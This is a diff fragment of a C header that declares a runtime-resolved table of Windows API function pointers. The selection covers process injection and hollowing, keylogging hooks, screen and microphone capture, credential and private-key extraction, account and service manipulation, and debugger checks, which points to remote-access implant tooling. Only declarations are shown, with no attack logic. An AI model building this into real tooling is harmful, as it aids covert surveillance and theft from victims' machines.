+/* ── ntdll ─────────────────────────────────────────────────────────────── */
+typedef LONG   (NTAPI *fn_NtCreateFile)(PHANDLE, ULONG, PVOID, PVOID, PLARGE_INTEGER, ULONG, ULONG, ULONG, ULONG, PVOID, ULONG);
+typedef LONG   (NTAPI *fn_NtCreateProcessEx)(PHANDLE, ULONG, PVOID, HANDLE, ULONG, HANDLE, HANDLE, HANDLE, ULONG);
+typedef LONG   (NTAPI *fn_NtCreateSection)(PHANDLE, ULONG, PVOID, PLARGE_INTEGER, ULONG, ULONG, HANDLE);
+typedef LONG   (NTAPI *fn_NtCreateThreadEx)(PHANDLE, ULONG, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef LONG   (NTAPI *fn_NtProtectVirtualMemory)(HANDLE, PVOID *, SIZE_T *, ULONG, PULONG);
+typedef LONG   (NTAPI *fn_NtQueryDirectoryFile)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID, ULONG, ULONG, BOOLEAN, PVOID, BOOLEAN);
+typedef LONG   (NTAPI *fn_NtQueryInformationProcess)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+typedef LONG   (NTAPI *fn_NtQuerySystemInformation)(ULONG, PVOID, ULONG, PULONG);
+typedef LONG   (NTAPI *fn_NtQueueApcThread)(HANDLE, PVOID, PVOID, PVOID, PVOID);
+typedef LONG   (NTAPI *fn_NtSetInformationFile)(HANDLE, PVOID, PVOID, ULONG, ULONG);
+typedef LONG   (NTAPI *fn_NtUnmapViewOfSection)(HANDLE, PVOID);
+typedef LONG   (NTAPI *fn_NtWriteVirtualMemory)(HANDLE, PVOID, PVOID, SIZE_T, PSIZE_T);
+typedef BOOLEAN(NTAPI *fn_RtlAddFunctionTable)(PVOID, DWORD, DWORD64);
+typedef void   (NTAPI *fn_RtlCaptureContext)(PCONTEXT);
+typedef LONG   (NTAPI *fn_RtlCreateProcessParametersEx)(PVOID *, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID, ULONG);
+typedef void   (NTAPI *fn_RtlInitUnicodeString)(PVOID, PCWSTR);
+
+/* ── gdi32 ─────────────────────────────────────────────────────────────── */
+typedef BOOL   (WINAPI *fn_BitBlt)(HDC, int, int, int, int, HDC, int, int, DWORD);
+typedef HBITMAP(WINAPI *fn_CreateCompatibleBitmap)(HDC, int, int);
+typedef HDC    (WINAPI *fn_CreateCompatibleDC)(HDC);
+typedef BOOL   (WINAPI *fn_DeleteDC)(HDC);
+typedef BOOL   (WINAPI *fn_DeleteObject)(HGDIOBJ);
+typedef int    (WINAPI *fn_GetDIBits)(HDC, HBITMAP, UINT, UINT, LPVOID, LPBITMAPINFO, UINT);
+typedef int    (WINAPI *fn_GetObjectA)(HANDLE, int, LPVOID);
+typedef HGDIOBJ(WINAPI *fn_SelectObject)(HDC, HGDIOBJ);
+typedef int    (WINAPI *fn_SetStretchBltMode)(HDC, int);
+typedef BOOL   (WINAPI *fn_StretchBlt)(HDC, int, int, int, int, HDC, int, int, int, int, DWORD);
+
+/* ── winmm ─────────────────────────────────────────────────────────────── */
+typedef MMRESULT (WINAPI *fn_waveInAddBuffer)(HWAVEIN, LPWAVEHDR, UINT);
+typedef MMRESULT (WINAPI *fn_waveInClose)(HWAVEIN);
+typedef MMRESULT (WINAPI *fn_waveInOpen)(LPHWAVEIN, UINT, LPCWAVEFORMATEX, DWORD_PTR, DWORD_PTR, DWORD);
+typedef MMRESULT (WINAPI *fn_waveInPrepareHeader)(HWAVEIN, LPWAVEHDR, UINT);
+typedef MMRESULT (WINAPI *fn_waveInReset)(HWAVEIN);
+typedef MMRESULT (WINAPI *fn_waveInStart)(HWAVEIN);
+typedef MMRESULT (WINAPI *fn_waveInStop)(HWAVEIN);
+typedef MMRESULT (WINAPI *fn_waveInUnprepareHeader)(HWAVEIN, LPWAVEHDR, UINT);
+
+/* ── netapi32 ──────────────────────────────────────────────────────────── */
+typedef DWORD  (WINAPI *fn_DsGetDcNameA)(LPCSTR, LPCSTR, GUID *, LPCSTR, ULONG, PDOMAIN_CONTROLLER_INFOA *);
+typedef DWORD  (WINAPI *fn_NetApiBufferFree)(LPVOID);
+typedef DWORD  (WINAPI *fn_NetGetJoinInformation)(LPCWSTR, LPWSTR *, PNETSETUP_JOIN_STATUS);
+typedef DWORD  (WINAPI *fn_NetLocalGroupAddMembers)(LPCWSTR, LPCWSTR, DWORD, LPBYTE, DWORD);
+typedef DWORD  (WINAPI *fn_NetSessionEnum)(LPWSTR, LPWSTR, LPWSTR, DWORD, LPBYTE *, DWORD, LPDWORD, LPDWORD, LPDWORD);
+typedef DWORD  (WINAPI *fn_NetShareEnum)(LPWSTR, DWORD, LPBYTE *, DWORD, LPDWORD, LPDWORD, LPDWORD);
+typedef DWORD  (WINAPI *fn_NetUserAdd)(LPCWSTR, DWORD, LPBYTE, LPDWORD);
+typedef DWORD  (WINAPI *fn_NetUserModalsGet)(LPCWSTR, DWORD, LPBYTE *);
+typedef DWORD  (WINAPI *fn_NetWkstaUserEnum)(LPWSTR, DWORD, LPBYTE *, DWORD, LPDWORD, LPDWORD, LPDWORD);
+
+/* ── iphlpapi ──────────────────────────────────────────────────────────── */
+typedef ULONG  (WINAPI *fn_GetAdaptersInfo)(PVOID, PULONG);
+typedef DWORD  (WINAPI *fn_GetIpAddrTable)(PVOID, PULONG, BOOL);
+typedef DWORD  (WINAPI *fn_GetIpNetTable)(PVOID, PULONG, BOOL);
+typedef DWORD  (WINAPI *fn_GetTcpTable)(PVOID, PDWORD, BOOL);
+typedef DWORD  (WINAPI *fn_SendARP)(DWORD, DWORD, PVOID, PULONG);
+
+/* ── crypt32 ───────────────────────────────────────────────────────────── */
+typedef BOOL        (WINAPI *fn_CertAddCertificateContextToStore)(HCERTSTORE, PCCERT_CONTEXT, DWORD, PCCERT_CONTEXT *);
+typedef BOOL        (WINAPI *fn_CertCloseStore)(HCERTSTORE, DWORD);
+typedef PCCERT_CONTEXT (WINAPI *fn_CertEnumCertificatesInStore)(HCERTSTORE, PCCERT_CONTEXT);
+typedef BOOL        (WINAPI *fn_CertGetEnhancedKeyUsage)(PCCERT_CONTEXT, DWORD, PCERT_ENHKEY_USAGE, DWORD *);
+typedef DWORD       (WINAPI *fn_CertNameToStrA)(DWORD, PCERT_NAME_BLOB, DWORD, LPSTR, DWORD);
+typedef HCERTSTORE  (WINAPI *fn_CertOpenStore)(LPCSTR, DWORD, HCRYPTPROV_LEGACY, DWORD, const void *);
+typedef HCERTSTORE  (WINAPI *fn_CertOpenSystemStoreA)(HCRYPTPROV_LEGACY, LPCSTR);
+typedef BOOL        (WINAPI *fn_CryptAcquireCertificatePrivateKey)(PCCERT_CONTEXT, DWORD, void *, HCRYPTPROV_OR_NCRYPT_KEY_HANDLE *, DWORD *, BOOL *);
+typedef BOOL        (WINAPI *fn_CryptBinaryToStringA)(const BYTE *, DWORD, DWORD, LPSTR, DWORD *);
+typedef BOOL        (WINAPI *fn_CryptStringToBinaryA)(LPCSTR, DWORD, DWORD, BYTE *, DWORD *, DWORD *, DWORD *);
+typedef BOOL        (WINAPI *fn_PFXExportCertStoreEx)(HCERTSTORE, CRYPT_DATA_BLOB *, LPCWSTR, void *, DWORD);
+
+/* ── shell32 ───────────────────────────────────────────────────────────── */
+typedef UINT   (WINAPI *fn_DragQueryFileA)(PVOID, UINT, LPSTR, UINT);
+typedef BOOL   (WINAPI *fn_ShellExecuteExA)(SHELLEXECUTEINFOA *);
+typedef HRESULT(WINAPI *fn_SHGetFolderPathA)(HWND, int, HANDLE, DWORD, LPSTR);
+
+/* ── ole32 ─────────────────────────────────────────────────────────────── */
+typedef HRESULT(WINAPI *fn_CLSIDFromString)(LPCOLESTR, LPCLSID);
+typedef HRESULT(WINAPI *fn_CoCreateInstance)(REFCLSID, LPUNKNOWN, DWORD, REFIID, LPVOID *);
+typedef HRESULT(WINAPI *fn_CoGetObject)(LPCWSTR, PVOID, REFIID, void **);
+typedef HRESULT(WINAPI *fn_CoInitialize)(LPVOID);
+typedef HRESULT(WINAPI *fn_CoInitializeEx)(LPVOID, DWORD);
+typedef HRESULT(WINAPI *fn_CoSetProxyBlanket)(IUnknown *, DWORD, DWORD, OLECHAR *, DWORD, DWORD, PVOID, DWORD);
+typedef void   (WINAPI *fn_CoUninitialize)(void);
+typedef HRESULT(WINAPI *fn_CreateStreamOnHGlobal)(HGLOBAL, BOOL, IStream **);
+
+/* ── oleaut32 ──────────────────────────────────────────────────────────── */
+typedef HRESULT(WINAPI *fn_SafeArrayAccessData)(SAFEARRAY *, void **);
+typedef SAFEARRAY *(WINAPI *fn_SafeArrayCreate)(VARTYPE, UINT, SAFEARRAYBOUND *);
+typedef HRESULT(WINAPI *fn_SafeArrayDestroy)(SAFEARRAY *);
+typedef HRESULT(WINAPI *fn_SafeArrayGetElement)(SAFEARRAY *, LONG *, void *);
+typedef HRESULT(WINAPI *fn_SafeArrayGetLBound)(SAFEARRAY *, UINT, LONG *);
+typedef HRESULT(WINAPI *fn_SafeArrayGetUBound)(SAFEARRAY *, UINT, LONG *);
+typedef HRESULT(WINAPI *fn_SafeArrayPutElement)(SAFEARRAY *, LONG *, void *);
+typedef HRESULT(WINAPI *fn_SafeArrayUnaccessData)(SAFEARRAY *);
+typedef BSTR   (WINAPI *fn_SysAllocString)(const OLECHAR *);
+typedef void   (WINAPI *fn_SysFreeString)(BSTR);
+typedef void   (WINAPI *fn_VariantClear)(VARIANTARG *);
+typedef void   (WINAPI *fn_VariantInit)(VARIANTARG *);
+
+/* ── bcrypt ────────────────────────────────────────────────────────────── */
+typedef LONG   (WINAPI *fn_BCryptCloseAlgorithmProvider)(PVOID, ULONG);
+typedef LONG   (WINAPI *fn_BCryptCreateHash)(PVOID, PVOID *, PUCHAR, ULONG, PUCHAR, ULONG, ULONG);
+typedef LONG   (WINAPI *fn_BCryptDecrypt)(PVOID, PUCHAR, ULONG, PVOID, PUCHAR, ULONG, PUCHAR, ULONG, ULONG *, ULONG);
+typedef LONG   (WINAPI *fn_BCryptDestroyHash)(PVOID);
+typedef LONG   (WINAPI *fn_BCryptDestroyKey)(PVOID);
+typedef LONG   (WINAPI *fn_BCryptEncrypt)(PVOID, PUCHAR, ULONG, PVOID, PUCHAR, ULONG, PUCHAR, ULONG, ULONG *, ULONG);
+typedef LONG   (WINAPI *fn_BCryptExportKey)(PVOID, PVOID, LPCWSTR, PUCHAR, ULONG, ULONG *, ULONG);
+typedef LONG   (WINAPI *fn_BCryptFinalizeKeyPair)(PVOID, ULONG);
+typedef LONG   (WINAPI *fn_BCryptFinishHash)(PVOID, PUCHAR, ULONG, ULONG);
+typedef LONG   (WINAPI *fn_BCryptGenerateKeyPair)(PVOID, PVOID *, ULONG, ULONG);
+typedef LONG   (WINAPI *fn_BCryptGenerateSymmetricKey)(PVOID, PVOID *, PUCHAR, ULONG, PUCHAR, ULONG, ULONG);
+typedef LONG   (WINAPI *fn_BCryptGenRandom)(PVOID, PUCHAR, ULONG, ULONG);
+typedef LONG   (WINAPI *fn_BCryptHashData)(PVOID, PUCHAR, ULONG, ULONG);
+typedef LONG   (WINAPI *fn_BCryptOpenAlgorithmProvider)(PVOID *, LPCWSTR, LPCWSTR, ULONG);
+typedef LONG   (WINAPI *fn_BCryptSetProperty)(PVOID, LPCWSTR, PUCHAR, ULONG, ULONG);
+
+/* ── secur32 ───────────────────────────────────────────────────────────── */
+typedef LONG   (WINAPI *fn_AcquireCredentialsHandleA)(LPSTR, LPSTR, ULONG, PVOID, PVOID, PVOID, PVOID, PVOID, PVOID);
+typedef LONG   (WINAPI *fn_DeleteSecurityContext)(PVOID);
+typedef LONG   (WINAPI *fn_FreeContextBuffer)(PVOID);
+typedef LONG   (WINAPI *fn_FreeCredentialsHandle)(PVOID);
+typedef LONG   (WINAPI *fn_InitializeSecurityContextA)(PVOID, PVOID, LPSTR, ULONG, ULONG, ULONG, PVOID, ULONG, PVOID, PVOID, PULONG, PVOID);
+typedef LONG   (NTAPI *fn_LsaCallAuthenticationPackage)(HANDLE, ULONG, PVOID, ULONG, PVOID *, PULONG, PULONG);
+typedef LONG   (NTAPI *fn_LsaConnectUntrusted)(PHANDLE);
+typedef LONG   (NTAPI *fn_LsaDeregisterLogonProcess)(HANDLE);
+typedef LONG   (NTAPI *fn_LsaFreeReturnBuffer)(PVOID);
+typedef LONG   (NTAPI *fn_LsaLookupAuthenticationPackage)(HANDLE, PVOID, PULONG);
+
+/* ── winhttp ───────────────────────────────────────────────────────────── */
+typedef BOOL   (WINAPI *fn_WinHttpAddRequestHeaders)(PVOID, LPCWSTR, DWORD, DWORD);
+typedef BOOL   (WINAPI *fn_WinHttpCloseHandle)(PVOID);
+typedef PVOID  (WINAPI *fn_WinHttpConnect)(PVOID, LPCWSTR, WORD, DWORD);
+typedef BOOL   (WINAPI *fn_WinHttpCrackUrl)(LPCWSTR, DWORD, DWORD, PVOID);
+typedef PVOID  (WINAPI *fn_WinHttpOpen)(LPCWSTR, DWORD, LPCWSTR, LPCWSTR, DWORD);
+typedef PVOID  (WINAPI *fn_WinHttpOpenRequest)(PVOID, LPCWSTR, LPCWSTR, LPCWSTR, LPCWSTR, LPCWSTR *, DWORD);
+typedef BOOL   (WINAPI *fn_WinHttpQueryDataAvailable)(PVOID, LPDWORD);
+typedef BOOL   (WINAPI *fn_WinHttpQueryHeaders)(PVOID, DWORD, LPCWSTR, LPVOID, LPDWORD, LPDWORD);
+typedef BOOL   (WINAPI *fn_WinHttpReadData)(PVOID, LPVOID, DWORD, LPDWORD);
+typedef BOOL   (WINAPI *fn_WinHttpReceiveResponse)(PVOID, LPVOID);
+typedef BOOL   (WINAPI *fn_WinHttpSendRequest)(PVOID, LPCWSTR, DWORD, LPVOID, DWORD, DWORD, DWORD_PTR);
+typedef BOOL   (WINAPI *fn_WinHttpSetOption)(PVOID, DWORD, LPVOID, DWORD);
+
+/* ── wininet ───────────────────────────────────────────────────────────── */
+typedef BOOL   (WINAPI *fn_HttpQueryInfoA)(PVOID, DWORD, LPVOID, LPDWORD, LPDWORD);
+typedef BOOL   (WINAPI *fn_HttpSendRequestA)(PVOID, LPCSTR, DWORD, LPVOID, DWORD);
+typedef BOOL   (WINAPI *fn_InternetReadFile)(PVOID, LPVOID, DWORD, LPDWORD);
+typedef BOOL   (WINAPI *fn_InternetWriteFile)(PVOID, LPCVOID, DWORD, LPDWORD);
+
+/* ── wldap32 ───────────────────────────────────────────────────────────── */
+#ifndef LDAPAPI
+#define LDAPAPI __cdecl
+#endif
+typedef PVOID  (LDAPAPI *fn_ldap_initA)(PCHAR, ULONG);
+typedef ULONG  (LDAPAPI *fn_ldap_simple_bind_sA)(PVOID, PCHAR, PCHAR);
+typedef ULONG  (LDAPAPI *fn_ldap_bind_sA)(PVOID, PCHAR, PCHAR, ULONG);
+typedef ULONG  (LDAPAPI *fn_ldap_set_option)(PVOID, int, void *);
+typedef ULONG        (LDAPAPI *fn_ldap_search_sA)(PVOID, PCHAR, ULONG, PCHAR, PCHAR *, ULONG, LDAPMessage **);
+typedef ULONG        (LDAPAPI *fn_ldap_count_entries)(PVOID, LDAPMessage *);
+typedef LDAPMessage *(LDAPAPI *fn_ldap_first_entry)(PVOID, LDAPMessage *);
+typedef LDAPMessage *(LDAPAPI *fn_ldap_next_entry)(PVOID, LDAPMessage *);
+typedef PCHAR        (LDAPAPI *fn_ldap_get_dnA)(PVOID, LDAPMessage *);
+typedef PCHAR       *(LDAPAPI *fn_ldap_get_valuesA)(PVOID, LDAPMessage *, PCHAR);
+typedef struct berval **(LDAPAPI *fn_ldap_get_values_lenA)(PVOID, LDAPMessage *, PCHAR);
+typedef ULONG        (LDAPAPI *fn_ldap_msgfree)(LDAPMessage *);
+typedef ULONG  (LDAPAPI *fn_ldap_memfreeA)(PCHAR);
+typedef ULONG  (LDAPAPI *fn_ldap_modify_sA)(PVOID, PCHAR, LDAPModA **);
+typedef ULONG  (LDAPAPI *fn_ldap_add_sA)(PVOID, PCHAR, LDAPModA **);
+typedef ULONG  (LDAPAPI *fn_ldap_unbind)(PVOID);
+typedef ULONG  (LDAPAPI *fn_ldap_value_freeA)(PCHAR *);
+typedef ULONG  (LDAPAPI *fn_ldap_value_free_len)(struct berval **);
+
+typedef struct {
+    /* ── kernel32 original ──────────────────────────────────────────────── */
+    fn_CreateFileA              pCreateFileA;
+    fn_WriteFile                pWriteFile;
+    fn_ReadFile                 pReadFile;
+    fn_CloseHandle              pCloseHandle;
+    fn_VirtualAlloc             pVirtualAlloc;
+    fn_VirtualProtect           pVirtualProtect;
+    fn_VirtualFree              pVirtualFree;
+    fn_CreateProcessA           pCreateProcessA;
+    fn_GetProcAddress           pGetProcAddress;
+    fn_LoadLibraryA             pLoadLibraryA;
+    fn_Sleep                    pSleep;
+    fn_CreateThread             pCreateThread;
+    fn_GetModuleHandleA         pGetModuleHandleA;
+    fn_ExitProcess              pExitProcess;
+    fn_GetLastError             pGetLastError;
+    fn_FreeConsole              pFreeConsole;
+    fn_WaitForSingleObject      pWaitForSingleObject;
+    fn_CreateWaitableTimerA     pCreateWaitableTimerA;
+    fn_SetWaitableTimer         pSetWaitableTimer;
+    fn_GetSystemInfo            pGetSystemInfo;
+    fn_GlobalMemoryStatusEx     pGlobalMemoryStatusEx;
+    fn_GetTickCount64           pGetTickCount64;
+    fn_IsDebuggerPresent        pIsDebuggerPresent;
+    fn_GetCurrentProcess        pGetCurrentProcess;
+    fn_VirtualAllocEx           pVirtualAllocEx;
+    fn_WriteProcessMemory       pWriteProcessMemory;
+    fn_CreateRemoteThread       pCreateRemoteThread;
+    fn_OpenProcess              pOpenProcess;
+    fn_CreateFileMappingA       pCreateFileMappingA;
+    fn_MapViewOfFile            pMapViewOfFile;
+    fn_UnmapViewOfFile          pUnmapViewOfFile;
+    fn_HeapAlloc                pHeapAlloc;
+    fn_HeapFree                 pHeapFree;
+    fn_GetProcessHeap           pGetProcessHeap;
+    fn_FlushInstructionCache    pFlushInstructionCache;
+    fn_FreeLibrary              pFreeLibrary;
+    /* ── kernel32 additions ─────────────────────────────────────────────── */
+    fn_AddVectoredExceptionHandler pAddVectoredExceptionHandler;
+    fn_ConnectNamedPipe         pConnectNamedPipe;
+    fn_CopyFileA                pCopyFileA;
+    fn_CreateDirectoryA         pCreateDirectoryA;
+    fn_CreateEventA             pCreateEventA;
+    fn_CreateEventW             pCreateEventW;
+    fn_CreateMutexA             pCreateMutexA;
+    fn_CreateNamedPipeA         pCreateNamedPipeA;
+    fn_CreatePipe               pCreatePipe;
+    fn_CreateProcessW           pCreateProcessW;
+    fn_CreateTimerQueueTimer    pCreateTimerQueueTimer;
+    fn_CreateToolhelp32Snapshot pCreateToolhelp32Snapshot;
+    fn_DeleteFileA              pDeleteFileA;
+    fn_DeleteFileW              pDeleteFileW;
+    fn_DeleteTimerQueueTimer    pDeleteTimerQueueTimer;
+    fn_DisconnectNamedPipe      pDisconnectNamedPipe;
+    fn_DuplicateHandle          pDuplicateHandle;
+    fn_ExpandEnvironmentStringsA pExpandEnvironmentStringsA;
+    fn_FileTimeToSystemTime     pFileTimeToSystemTime;
+    fn_FindClose                pFindClose;
+    fn_FindFirstFileA           pFindFirstFileA;
+    fn_FindNextFileA            pFindNextFileA;
+    fn_FlushFileBuffers         pFlushFileBuffers;
+    fn_GetCommandLineA          pGetCommandLineA;
+    fn_GetCurrentDirectoryA     pGetCurrentDirectoryA;
+    fn_GetCurrentProcessId      pGetCurrentProcessId;
+    fn_GetCurrentThread         pGetCurrentThread;
+    fn_GetCurrentThreadId       pGetCurrentThreadId;
+    fn_GetDriveTypeA            pGetDriveTypeA;
+    fn_GetEnvironmentVariableA  pGetEnvironmentVariableA;
+    fn_GetExitCodeProcess       pGetExitCodeProcess;
+    fn_GetExitCodeThread        pGetExitCodeThread;
+    fn_GetFileAttributesA       pGetFileAttributesA;
+    fn_GetFileAttributesExA     pGetFileAttributesExA;
+    fn_GetFileSize              pGetFileSize;
+    fn_GetFileSizeEx            pGetFileSizeEx;
+    fn_GetFileTime              pGetFileTime;
+    fn_GetFullPathNameA         pGetFullPathNameA;
+    fn_GetLogicalDrives         pGetLogicalDrives;
+    fn_GetModuleFileNameA       pGetModuleFileNameA;
+    fn_GetOverlappedResult      pGetOverlappedResult;
+    fn_GetStdHandle             pGetStdHandle;
+    fn_GetSystemDirectoryA      pGetSystemDirectoryA;
+    fn_GetSystemDirectoryW      pGetSystemDirectoryW;
+    fn_GetSystemTimeAsFileTime  pGetSystemTimeAsFileTime;
+    fn_GetTempPathA             pGetTempPathA;
+    fn_GetTempPathW             pGetTempPathW;
+    fn_GetThreadContext         pGetThreadContext;
+    fn_GetTickCount             pGetTickCount;
+    fn_GetWindowsDirectoryA     pGetWindowsDirectoryA;
+    fn_GlobalAlloc              pGlobalAlloc;
+    fn_GlobalLock               pGlobalLock;
+    fn_GlobalSize               pGlobalSize;
+    fn_GlobalUnlock             pGlobalUnlock;
+    fn_LocalFileTimeToFileTime  pLocalFileTimeToFileTime;
+    fn_LocalFree                pLocalFree;
+    fn_Module32First            pModule32First;
+    fn_Module32Next             pModule32Next;
+    fn_MultiByteToWideChar      pMultiByteToWideChar;
+    fn_OpenEventA               pOpenEventA;
+    fn_OpenMutexA               pOpenMutexA;
+    fn_OpenThread               pOpenThread;
+    fn_PeekNamedPipe            pPeekNamedPipe;
+    fn_Process32First           pProcess32First;
+    fn_Process32Next            pProcess32Next;
+    fn_QueryFullProcessImageNameA pQueryFullProcessImageNameA;
+    fn_QueryPerformanceCounter  pQueryPerformanceCounter;
+    fn_QueryPerformanceFrequency pQueryPerformanceFrequency;
+    fn_ReadProcessMemory        pReadProcessMemory;
+    fn_ReleaseMutex             pReleaseMutex;
+    fn_RemoveDirectoryA         pRemoveDirectoryA;
+    fn_ResumeThread             pResumeThread;
+    fn_SetCurrentDirectoryA     pSetCurrentDirectoryA;
+    fn_SetDllDirectoryA         pSetDllDirectoryA;
+    fn_SetEndOfFile             pSetEndOfFile;
+    fn_SetEvent                 pSetEvent;
+    fn_SetFileAttributesA       pSetFileAttributesA;
+    fn_SetFilePointer           pSetFilePointer;
+    fn_SetFileTime              pSetFileTime;
+    fn_SetHandleInformation     pSetHandleInformation;
+    fn_SetNamedPipeHandleState  pSetNamedPipeHandleState;
+    fn_SetThreadContext         pSetThreadContext;
+    fn_SuspendThread            pSuspendThread;
+    fn_SystemTimeToFileTime     pSystemTimeToFileTime;
+    fn_TerminateProcess         pTerminateProcess;
+    fn_TerminateThread          pTerminateThread;
+    fn_Thread32First            pThread32First;
+    fn_Thread32Next             pThread32Next;
+    fn_VirtualFreeEx            pVirtualFreeEx;
+    fn_VirtualProtectEx         pVirtualProtectEx;
+    fn_WaitNamedPipeA           pWaitNamedPipeA;
+    fn_WideCharToMultiByte      pWideCharToMultiByte;
+    /* ── user32 ─────────────────────────────────────────────────────────── */
+    fn_FindWindowA              pFindWindowA;
+    fn_CallNextHookEx           pCallNextHookEx;
+    fn_CloseClipboard           pCloseClipboard;
+    fn_DestroyWindow            pDestroyWindow;
+    fn_DispatchMessageA         pDispatchMessageA;
+    fn_EmptyClipboard           pEmptyClipboard;
+    fn_GetAsyncKeyState         pGetAsyncKeyState;
+    fn_GetClipboardData         pGetClipboardData;
+    fn_GetClipboardSequenceNumber pGetClipboardSequenceNumber;
+    fn_GetDC                    pGetDC;
+    fn_GetDesktopWindow         pGetDesktopWindow;
+    fn_GetForegroundWindow      pGetForegroundWindow;
+    fn_GetKeyboardLayout        pGetKeyboardLayout;
+    fn_GetKeyState              pGetKeyState;
+    fn_GetSystemMetrics         pGetSystemMetrics;
+    fn_GetWindowTextW           pGetWindowTextW;
+    fn_GetWindowThreadProcessId pGetWindowThreadProcessId;
+    fn_OpenClipboard            pOpenClipboard;
+    fn_PeekMessageA             pPeekMessageA;
+    fn_ReleaseDC                pReleaseDC;
+    fn_SendInput                pSendInput;
+    fn_SendMessageA             pSendMessageA;
+    fn_SetClipboardData         pSetClipboardData;
+    fn_SetWindowsHookExA        pSetWindowsHookExA;
+    fn_ToUnicodeEx              pToUnicodeEx;
+    fn_TranslateMessage         pTranslateMessage;
+    fn_UnhookWindowsHookEx      pUnhookWindowsHookEx;
+    /* ── advapi32 ───────────────────────────────────────────────────────── */
+    fn_GetUserNameA             pGetUserNameA;
+    fn_GetComputerNameA         pGetComputerNameA;
+    fn_AdjustTokenPrivileges    pAdjustTokenPrivileges;
+    fn_AllocateAndInitializeSid pAllocateAndInitializeSid;
+    fn_ChangeServiceConfig2A    pChangeServiceConfig2A;
+    fn_ChangeServiceConfigA     pChangeServiceConfigA;
+    fn_CheckTokenMembership     pCheckTokenMembership;
+    fn_CloseServiceHandle       pCloseServiceHandle;
+    fn_ControlService           pControlService;
+    fn_CreateProcessAsUserA     pCreateProcessAsUserA;
+    fn_CreateProcessWithTokenW  pCreateProcessWithTokenW;
+    fn_CreateServiceA           pCreateServiceA;
+    fn_CryptAcquireContextA     pCryptAcquireContextA;
+    fn_CryptGenRandom           pCryptGenRandom;
+    fn_CryptReleaseContext      pCryptReleaseContext;
+    fn_CryptUnprotectData       pCryptUnprotectData;
+    fn_DeleteService            pDeleteService;
+    fn_DuplicateTokenEx         pDuplicateTokenEx;
+    fn_FreeSid                  pFreeSid;
+    fn_GetTokenInformation      pGetTokenInformation;
+    fn_ImpersonateLoggedOnUser  pImpersonateLoggedOnUser;
+    fn_LogonUserA               pLogonUserA;
+    fn_LookupAccountSidA        pLookupAccountSidA;
+    fn_LookupPrivilegeNameA     pLookupPrivilegeNameA;
+    fn_LookupPrivilegeValueA    pLookupPrivilegeValueA;
+    fn_OpenProcessToken         pOpenProcessToken;
+    fn_OpenSCManagerA           pOpenSCManagerA;
+    fn_OpenServiceA             pOpenServiceA;
+    fn_QueryServiceStatusEx     pQueryServiceStatusEx;
+    fn_RegCloseKey              pRegCloseKey;
+    fn_RegConnectRegistryA      pRegConnectRegistryA;
+    fn_RegCreateKeyExA          pRegCreateKeyExA;
+    fn_RegDeleteKeyA            pRegDeleteKeyA;
+    fn_RegDeleteTreeA           pRegDeleteTreeA;
+    fn_RegDeleteValueA          pRegDeleteValueA;
+    fn_RegEnumKeyA              pRegEnumKeyA;
+    fn_RegEnumKeyExA            pRegEnumKeyExA;
+    fn_RegEnumValueA            pRegEnumValueA;
+    fn_RegLoadKeyA              pRegLoadKeyA;
+    fn_RegOpenKeyExA            pRegOpenKeyExA;
+    fn_RegQueryInfoKeyA         pRegQueryInfoKeyA;
+    fn_RegQueryValueExA         pRegQueryValueExA;
+    fn_RegQueryValueExW         pRegQueryValueExW;
+    fn_RegSaveKeyA              pRegSaveKeyA;
+    fn_RegSetValueExA           pRegSetValueExA;
+    fn_RegUnLoadKeyA            pRegUnLoadKeyA;
+    fn_RevertToSelf             pRevertToSelf;
+    fn_StartServiceA            pStartServiceA;
+    /* ── ws2_32 ─────────────────────────────────────────────────────────── */
+    fn_WSAStartup               pWSAStartup;
+    fn_WSACleanup               pWSACleanup;
+    fn_WSAGetLastError          pWSAGetLastError;
+    fn_accept                   paccept;
+    fn_bind                     pbind;
+    fn_closesocket              pclosesocket;
+    fn_connect                  pconnect;
+    fn_freeaddrinfo             pfreeaddrinfo;
+    fn_getaddrinfo              pgetaddrinfo;
+    fn_gethostbyname            pgethostbyname;
+    fn_getsockopt               pgetsockopt;
+    fn_inet_addr                pinet_addr;
+    fn_inet_ntoa                pinet_ntoa;
+    fn_ioctlsocket              pioctlsocket;
+    fn_listen                   plisten;
+    fn_recv                     precv;
+    fn_recvfrom                 precvfrom;
+    fn_select                   pselect;
+    fn_send                     psend;
+    fn_sendto                   psendto;
+    fn_setsockopt               psetsockopt;
+    fn_socket                   psocket;
+    /* ── ntdll ──────────────────────────────────────────────────────────── */
+    fn_NtCreateFile             pNtCreateFile;
+    fn_NtCreateProcessEx        pNtCreateProcessEx;
+    fn_NtCreateSection          pNtCreateSection;
+    fn_NtCreateThreadEx         pNtCreateThreadEx;
+    fn_NtProtectVirtualMemory   pNtProtectVirtualMemory;
+    fn_NtQueryDirectoryFile     pNtQueryDirectoryFile;
+    fn_NtQueryInformationProcess pNtQueryInformationProcess;
+    fn_NtQuerySystemInformation pNtQuerySystemInformation;
+    fn_NtQueueApcThread         pNtQueueApcThread;
+    fn_NtSetInformationFile     pNtSetInformationFile;
+    fn_NtUnmapViewOfSection     pNtUnmapViewOfSection;
+    fn_NtWriteVirtualMemory     pNtWriteVirtualMemory;
+    fn_RtlAddFunctionTable      pRtlAddFunctionTable;
+    fn_RtlCaptureContext        pRtlCaptureContext;
+    fn_RtlCreateProcessParametersEx pRtlCreateProcessParametersEx;
+    fn_RtlInitUnicodeString     pRtlInitUnicodeString;
+    /* ── gdi32 ──────────────────────────────────────────────────────────── */
+    fn_BitBlt                   pBitBlt;
+    fn_CreateCompatibleBitmap   pCreateCompatibleBitmap;
+    fn_CreateCompatibleDC       pCreateCompatibleDC;
+    fn_DeleteDC                 pDeleteDC;
+    fn_DeleteObject             pDeleteObject;
+    fn_GetDIBits                pGetDIBits;
+    fn_GetObjectA               pGetObjectA;
+    fn_SelectObject             pSelectObject;
+    fn_SetStretchBltMode        pSetStretchBltMode;
+    fn_StretchBlt               pStretchBlt;
+    /* ── winmm ──────────────────────────────────────────────────────────── */
+    fn_waveInAddBuffer          pwaveInAddBuffer;
+    fn_waveInClose              pwaveInClose;
+    fn_waveInOpen               pwaveInOpen;
+    fn_waveInPrepareHeader      pwaveInPrepareHeader;
+    fn_waveInReset              pwaveInReset;
+    fn_waveInStart              pwaveInStart;
+    fn_waveInStop               pwaveInStop;
+    fn_waveInUnprepareHeader    pwaveInUnprepareHeader;
